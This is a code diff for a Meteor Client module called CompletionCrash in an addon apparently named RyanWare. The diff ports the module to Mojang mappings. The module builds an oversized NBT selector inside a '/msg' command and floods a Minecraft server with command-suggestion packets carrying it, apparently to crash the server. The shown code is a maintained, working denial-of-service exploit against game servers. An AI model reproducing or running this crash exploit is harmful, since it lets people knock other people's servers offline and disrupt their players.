@@ -6,8 +6,8 @@ import meteordevelopment.meteorclient.settings.Setting;
 import meteordevelopment.meteorclient.settings.SettingGroup;
 import meteordevelopment.meteorclient.systems.modules.Module;
 import meteordevelopment.orbit.EventHandler;
-import net.minecraft.client.MinecraftClient;
-import net.minecraft.network.packet.c2s.play.RequestCommandCompletionsC2SPacket;
+import net.minecraft.client.Minecraft;
+import net.minecraft.network.protocol.game.ServerboundCommandSuggestionPacket;
 import smilerryan.ryanware.RyanWare;
 import meteordevelopment.meteorclient.settings.BoolSetting;
 
@@ -46,7 +46,7 @@ public class CompletionCrash extends Module {
         String message = "msg @a[nbt={PAYLOAD}]";
         String partialCommand = message.replace("{PAYLOAD}", overflow);
         for (int i = 0; i < packets.get(); i++) {
-            MinecraftClient.getInstance().player.networkHandler.sendPacket(new RequestCommandCompletionsC2SPacket(0, partialCommand));
+            Minecraft.getInstance().player.connection.send(new ServerboundCommandSuggestionPacket(0, partialCommand));
         }
 
         if (autoToggle.get()) { this.toggle(); }
